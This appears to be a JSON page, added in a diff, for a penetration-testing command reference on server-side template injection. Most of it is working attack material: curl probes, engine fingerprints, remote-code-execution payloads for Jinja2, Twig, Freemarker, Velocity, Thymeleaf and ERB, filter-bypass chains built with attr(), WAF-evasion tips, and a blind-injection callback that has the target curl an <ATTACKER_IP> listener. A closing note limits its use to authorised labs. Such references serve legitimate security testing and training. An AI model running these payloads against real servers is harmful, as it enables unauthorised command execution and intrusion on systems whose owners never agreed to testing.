@@ -1,0 +1,423 @@
+{
+ "slug": "ssti",
+ "title": "Server-Side Template Injection — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🧬",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 55,
+ "reviewed": "2026-12-11",
+ "tags": [
+  "ssti"
+ ],
+ "description": "server-side template injection happens when user input is concatenated into a template before it is rendered. The engine evaluates your text as code, so `{{7*7}}` becomes `49` and a class walker becomes a shell. The work is proving evaluation, naming the engine, then using the shortest engine-specific path to command execution.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "ssti-detect-template-injection",
+   "title": "Detect template injection",
+   "rawTitle": "Detect template injection",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ssti-01",
+     "n": "01",
+     "title": "Send arithmetic probes",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7B7*7%7D%7D\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%24%7B7*7%7D\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%3C%25%3D%207*7%20%25%3E\"\ncurl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -d '{\"name\":\"{{7*7}}\"}'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`49` where the literal `{{7*7}}` should have been echoed, in a field name, an email template, a filename, a PDF title or an error page.",
+      "decision": "`49` appears → the input reaches a template engine; go to Step 02. The literal text appears → try a different sink before giving up. An error page appears → read the engine name from it and confirm in Step 02.",
+      "next": "Step 02.",
+      "mistake": "testing only the visible query parameter. Header values, JSON fields, filenames, order notes and support-ticket bodies are often rendered later by a template.",
+      "evidence": "the request, the response line with `49`, and the type of page that rendered it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ssti-02",
+     "n": "02",
+     "title": "Name the engine",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "{{7*7}}      Jinja2, Twig, Nunjucks, Pebble  -> 49\n{{7*'7'}}    Jinja2 -> 7777777   unpatched Twig -> 49\n${7*7}       Freemarker, Velocity, JSP EL    -> 49\n*{7*7}       Thymeleaf (Spring)              -> 49\n<%= 7*7 %>   ERB, EJS, ASP                   -> 49\n#{7*7}       Ruby string interpolation       -> 49"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7B7*'7'%7D%7D\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7B7%2F0%7D%7D\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the multiplication identity (`7777777` means Jinja2), a traceback that names Twig, FreeMarker, Velocity, Thymeleaf or ERB, or an error that quotes a library.",
+      "decision": "Jinja2 → Step 04. Twig → Step 05. Anything Java or Ruby → Step 06. Still ambiguous → continue to Step 03 and use a payload that fails differently per engine.",
+      "next": "Step 03 if the engine is still unknown, otherwise Step 04, 05 or 06.",
+      "mistake": "treating `{{7*7}}` alone as proof of Jinja2. Twig, Nunjucks and Pebble answer the same way.",
+      "evidence": "the probe, the response, and the engine version from the error or the `Server`/`X-Powered-By` headers."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ssti-03",
+     "n": "03",
+     "title": "Confirm evaluation in non-reflected sinks",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/x-www-form-urlencoded\" \\\n  --data-urlencode \"name=canary{{7*7}}1337\"\ncurl -sS -H \"User-Agent: canary{{7*7}}1337\" \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?q={{7*7}}\" -o /tmp/ssti.html\ngrep -n \"canary.*49\\|49.*1337\" /tmp/ssti.html"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the evaluated value inside a generated document (PDF, invoice, report, email preview) or inside a value that is written to a file and read back later.",
+      "decision": "evaluation fires in a stored or generated artefact → that is the injection point to exploit, even if the live response looks clean. No sink evaluates → the first hit was client-side or a coincidence; re-test the input that produced it.",
+      "next": "Step 04, 05 or 06 for the engine named in Step 02.",
+      "mistake": "assuming the sink is the page you sent the request to. Grep the response body, generated files, mail headers and logs for the evaluated value.",
+      "evidence": "the input, the artefact, and the evaluated `49` inside it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ssti-exploit-by-engine",
+   "title": "Exploit by engine",
+   "rawTitle": "Exploit by engine",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ssti-04",
+     "n": "04",
+     "title": "Jinja2 (Flask, Django-adjacent)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "{{ config }}\n{{ config.__class__.__init__.__globals__['os'].popen('id').read() }}\n{{ cycler.__init__.__globals__.os.popen('id').read() }}\n{{ lipsum.__globals__[\"os\"].popen(\"id\").read() }}\n{{ ''.__class__.__mro__[1].__subclasses__() }}"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7Bcycler.__init__.__globals__.os.popen('id').read()%7D%7D\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`uid=33(www-data)` or equivalent in the response, or the full object graph from `subclasses()`.",
+      "decision": "`os` results → command execution; you can stop at Step 07 and record it. The payload is filtered → rebuild it with `|attr()` in Step 05, or move to Step 06 if the app is not Python.",
+      "next": "Step 07 (prove and record) once a command runs.",
+      "mistake": "assuming every `{{ }}` is Jinja2. A Django template will render the braces literally and the payload tells you nothing about Python.",
+      "evidence": "the payload, the command output, and the parameter that carried it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ssti-05",
+     "n": "05",
+     "title": "Jinja2 with a filter in the way",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "{{ ''|attr('__class__')|attr('__mro__')|attr('__getitem__')(1)|attr('__subclasses__')() }}\n{{ request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')() }}"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the same object graph and command output, built without dots, underscores or quotes that the filter blocks.",
+      "decision": "the filtered variant returns output → the filter is bypassed; record the exact bypass. It is also blocked → enumerate the blocked token and try the `request.application` chain or a different global (`url_for`, `get_flashed_messages`).",
+      "next": "Step 07.",
+      "mistake": "sending a payload the WAF blocks over and over. Change the structure (attributes, indexing, string concatenation) instead of the command.",
+      "evidence": "the blocked payload, the bypass, and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ssti-06",
+     "n": "06",
+     "title": "Twig, Freemarker, Velocity, Thymeleaf or ERB",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "Twig 1.x   {{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}\nTwig 1.x   {{['id']|map('system')|join}}\nTwig 1.x   {{['id']|filter('system')}}\nFreemarker <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}\nVelocity   #set($x=$class.inspect(\"java.lang.Runtime\").type.getRuntime().exec(\"id\"))\nThymeleaf  *{T(java.lang.Runtime).getRuntime().exec('id')}\nERB        <%= system('id') %>   <%= `id` %>"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS --data-urlencode \"name=<#assign ex=\\\"freemarker.template.utility.Execute\\\"?new()>\\${ex(\\\"id\\\")}\" \\\n  \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "command output or an engine error that shows the class/utility was loaded.",
+      "decision": "output → Step 07. Sandbox or class-loader error → the engine is patched for that gadget; try the engine's sandbox escape or move to a different feature (report template, PDF export, email preview).",
+      "next": "Step 07.",
+      "mistake": "pasting a Twig payload into Freemarker. The engine named in Step 02 decides which syntax is legal.",
+      "evidence": "the engine, the payload, and the output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ssti-07",
+     "n": "07",
+     "title": "Prove execution and reach out-of-band",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# listener for blind injection\npython3 -m http.server <LOCAL_PORT>"
+      },
+      {
+       "lang": "text",
+       "code": "{{ cycler.__init__.__globals__.os.popen('curl http://<ATTACKER_IP>:<LOCAL_PORT>/ssti').read() }}\n<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"curl http://<ATTACKER_IP>:<LOCAL_PORT>/ssti\")}"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>?name=%7B%7Bcycler.__init__.__globals__.os.popen('id').read()%7D%7D\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the command output in the page, or a GET for `/ssti` in the listener log when the response is blank.",
+      "decision": "out-of-band hit → blind RCE confirmed; report it with the callback. No hit and no output → the payload may be evaluated in a sandboxed context; record the evaluated arithmetic from Step 01 as the finding and stop.",
+      "next": "evidence capture and cleanup.",
+      "mistake": "calling blind SSTI \"not exploitable\" because the page did not change. A callback proves the command ran.",
+      "evidence": "the payload, the command output or listener log, and the timestamp."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ssti",
+     "tags": [
+      "ssti"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ssti-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "`{{7*7}}` renders `49`",
+       "Name the engine (Step 02)",
+       "Report it as Jinja2 immediately"
+      ],
+      [
+       "`{{7*'7'}}` renders `7777777`",
+       "Jinja2 path (Step 04)",
+       "Continue guessing"
+      ],
+      [
+       "`${7*7}` renders `49`",
+       "Java/Ruby engines (Step 06)",
+       "Use Jinja2 syntax"
+      ],
+      [
+       "Evaluation only in a PDF or email",
+       "Treat the sink as the target",
+       "Test only the visible page"
+      ],
+      [
+       "Payload blocked by a filter",
+       "Rebuild with `attr()` (Step 05)",
+       "Resend the same payload"
+      ],
+      [
+       "Page never changes",
+       "Callback test (Step 07)",
+       "Declare it unexploitable"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ssti-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "Braces render literally",
+       "Not a template sink, or auto-escaped",
+       "Try another sink (headers, filenames, stored fields)"
+      ],
+      [
+       "`49` but payload does nothing",
+       "Sandbox or restricted globals",
+       "Enumerate available globals; try the engine's documented escape"
+      ],
+      [
+       "Traceback leaks source paths",
+       "Debug mode on",
+       "Record it; it also names the engine"
+      ],
+      [
+       "WAF blocks `{{`",
+       "Signature filtering",
+       "Encode the braces, split the expression, or use `{%` blocks"
+      ],
+      [
+       "Callback never arrives",
+       "Egress filtering",
+       "Try DNS, or read the command output in the response"
+      ],
+      [
+       "Works once then errors",
+       "Template cached after first render",
+       "Reopen the feature or use a new session"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ssti-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The exact input and the parameter, header or file field that carried it.",
+      "The evaluated arithmetic and the engine fingerprint.",
+      "The command output, or the out-of-band callback with its timestamp.",
+      "Whether the sink was reflected, stored or generated into a document.",
+      "Cleanup of any stored payload or template change."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ssti-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "PortSwigger server-side template injection:",
+      "OWASP WSTG — testing for SSTI:",
+      "`man curl`."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ssti-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands and payloads were adapted from the private lotus-vault field notes and syntax-checked against the locally installed `curl` and `python3`. No target or template engine was contacted, so every step is **Documented**. Engine behaviour, sandboxing and filter rules are environment dependent; Steps 04–07 are **Conditional** and only run against an authorised lab."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 12
+}
